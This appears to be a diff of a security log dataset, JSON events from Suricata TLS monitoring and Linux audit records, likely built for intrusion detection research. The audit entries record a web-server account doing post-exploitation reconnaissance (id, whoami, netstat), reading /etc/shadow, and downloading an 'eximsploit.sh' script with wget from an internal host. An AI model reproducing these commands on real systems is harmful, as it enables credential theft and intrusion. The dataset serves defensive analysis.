+            "subject": "CN=mail.cup.com",
+            "issuerdn": "CN=ChangeMe",
+            "sni": "mail.cup.com",
+            "version": "TLS 1.2",
+            "dest_ip": "192.168.10.154",
+            "dest_port": 443,
+            "proto": "TCP",
+            "flow_id": 535900217651790
+        }
+    },
+    {
+        "id": "c45565d0fcd4",
+        "timestamp": "2020-03-01T14:18:47.388648+00:00",
+        "log_source": "suricata",
+        "host": null,
+        "event_type": "tls_session",
+        "severity": "monitor",
+        "username": null,
+        "source_ip": "192.168.10.190",
+        "details": {
+            "subject": "CN=mail.cup.com",
+            "issuerdn": "CN=ChangeMe",
+            "sni": "mail.cup.com",
+            "version": "TLS 1.2",
+            "dest_ip": "192.168.10.154",
+            "dest_port": 443,
+            "proto": "TCP",
+            "flow_id": 1529050305125128
+        }
+    },
+    {
+        "id": "5a047d578ab9",
+        "timestamp": "2020-03-01T14:36:33.625325+00:00",
+        "log_source": "suricata",
+        "host": null,
+        "event_type": "tls_session",
+        "severity": "monitor",
+        "username": null,
+        "source_ip": "192.168.10.190",
+        "details": {
+            "subject": "CN=mail.cup.com",
+            "issuerdn": "CN=ChangeMe",
+            "sni": "mail.cup.com",
+            "version": "TLS 1.2",
+            "dest_ip": "192.168.10.154",
+            "dest_port": 443,
+            "proto": "TCP",
+            "flow_id": 446349249180569
+        }
+    },
+    {
+        "id": "63d02cc7b0f7",
+        "timestamp": "2020-03-01T17:37:13.517733+00:00",
+        "log_source": "suricata",
+        "host": null,
+        "event_type": "tls_session",
+        "severity": "monitor",
+        "username": null,
+        "source_ip": "192.168.10.200",
+        "details": {
+            "subject": "CN=mail.cup.com",
+            "issuerdn": "CN=ChangeMe",
+            "sni": "mail.cup.com",
+            "version": "TLS 1.2",
+            "dest_ip": "192.168.10.154",
+            "dest_port": 443,
+            "proto": "TCP",
+            "flow_id": 1765265696739060
+        }
+    },
+    {
+        "id": "5815d4bca866",
+        "timestamp": "2020-03-01T20:55:41.064736+00:00",
+        "log_source": "suricata",
+        "host": null,
+        "event_type": "tls_session",
+        "severity": "monitor",
+        "username": null,
+        "source_ip": "192.168.10.200",
+        "details": {
+            "subject": "CN=mail.cup.com",
+            "issuerdn": "CN=ChangeMe",
+            "sni": "mail.cup.com",
+            "version": "TLS 1.2",
+            "dest_ip": "192.168.10.154",
+            "dest_port": 443,
+            "proto": "TCP",
+            "flow_id": 291764129622723
+        }
+    },
+    {
+        "id": "98a0e39a5688",
         "timestamp": "2020-02-29T05:32:28.817000",
         "log_source": "audit",
         "host": null,
@@ -3147,10 +6191,12 @@
         "details": {
             "argv": [
                 "sh",
-                "-c"
+                "-c",
+                "/usr/lib/sendmail -oi -f 'giovanni@mail.spiral.com' -- 'margareta@mail.spiral.com'"
             ],
-            "command": "sh -c",
+            "command": "sh -c /usr/lib/sendmail -oi -f 'giovanni@mail.spiral.com' -- 'margareta@mail.spiral.com'",
             "uid": "33",
+            "gid": "33",
             "auid": "4294967295",
             "pid": "25546",
             "ppid": "25368",
@@ -3166,7 +6212,7 @@
         }
     },
     {
-        "id": "a2921166610a",
+        "id": "157027b130a1",
         "timestamp": "2020-02-29T05:32:28.825000",
         "log_source": "audit",
         "host": null,
@@ -3185,6 +6231,7 @@
             ],
             "command": "/usr/lib/sendmail -oi -f giovanni@mail.spiral.com -- margareta@mail.spiral.com",
             "uid": "33",
+            "gid": "33",
             "auid": "4294967295",
             "pid": "25547",
             "ppid": "25546",
@@ -3201,7 +6248,7 @@
         }
     },
     {
-        "id": "33f5ad27f2b1",
+        "id": "5cbcb1e3bc6b",
         "timestamp": "2020-02-29T05:47:01.381000",
         "log_source": "audit",
         "host": null,
@@ -3217,6 +6264,7 @@
             ],
             "command": "run-parts --report /etc/cron.hourly",
             "uid": "0",
+            "gid": "0",
             "auid": "0",
             "pid": "25824",
             "ppid": "25822",
@@ -3232,7 +6280,7 @@
         }
     },
     {
-        "id": "38a2bf2eede3",
+        "id": "4f22b08c5c00",
         "timestamp": "2020-02-29T11:55:01.092000",
         "log_source": "audit",
         "host": null,
@@ -3249,6 +6297,7 @@
             ],
             "command": "cp -p /var/lib/dpkg/status dpkg.status",
             "uid": "0",
+            "gid": "0",
             "auid": "0",
             "pid": "27496",
             "ppid": "27494",
@@ -3264,7 +6313,7 @@
         }
     },
     {
-        "id": "e376bda2d932",
+        "id": "7be15a0055ef",
         "timestamp": "2020-03-05T01:00:01.118000",
         "log_source": "audit",
         "host": null,
@@ -3278,6 +6327,7 @@
             ],
             "command": "id",
             "uid": "33",
+            "gid": "33",
             "auid": "4294967295",
             "pid": "30011",
             "ppid": "25368",
@@ -3292,7 +6342,7 @@
         }
     },
     {
-        "id": "ba0c48d6531d",
+        "id": "7bc28e09cb82",
         "timestamp": "2020-03-05T01:00:06.442000",
         "log_source": "audit",
         "host": null,
@@ -3306,6 +6356,7 @@
             ],
             "command": "whoami",
             "uid": "33",
+            "gid": "33",
             "auid": "4294967295",
             "pid": "30014",
             "ppid": "25368",
@@ -3320,7 +6371,7 @@
         }
     },
     {
-        "id": "715c13f11078",
+        "id": "bec4c818f9e3",
         "timestamp": "2020-03-05T01:00:13.907000",
         "log_source": "audit",
         "host": null,
@@ -3335,6 +6386,7 @@
             ],
             "command": "netstat -nau",
             "uid": "33",
+            "gid": "33",
             "auid": "4294967295",
             "pid": "30019",
             "ppid": "25368",
@@ -3349,7 +6401,7 @@
         }
     },
     {
-        "id": "59f59be3d6de",
+        "id": "608ac2e70823",
         "timestamp": "2020-03-05T01:00:29.551000",
         "log_source": "audit",
         "host": null,
@@ -3360,6 +6412,7 @@
         "details": {
             "path": "/etc/shadow",
             "uid": "33",
+            "gid": "33",
             "auid": "4294967295",
             "pid": "30024",
             "ppid": "25368",
@@ -3375,7 +6428,7 @@
         }
     },
     {
-        "id": "50cd1945b3b8",
+        "id": "4091eccd97df",
         "timestamp": "2020-03-05T01:00:44.003000",
         "log_source": "audit",
         "host": null,
@@ -3390,6 +6443,7 @@
             ],
             "command": "wget http://192.168.10.238/eximsploit.sh",
             "uid": "33",
+            "gid": "33",
             "auid": "4294967295",
             "pid": "30031",
             "ppid": "25368",
